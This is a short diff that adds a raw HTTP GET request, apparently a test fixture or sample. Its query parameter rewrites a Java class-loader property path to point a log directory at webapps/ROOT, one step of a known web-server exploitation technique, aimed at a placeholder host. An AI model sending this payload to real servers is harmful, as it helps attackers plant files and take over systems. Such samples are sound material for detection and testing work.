@@ -1,0 +1,4 @@
+GET /a?file=class.module.classLoader.resources.context.parent.pipeline.first.directory%3Dwebapps%2FROOT HTTP/1.1
+Host: demo.example.com
+Connection: close
+
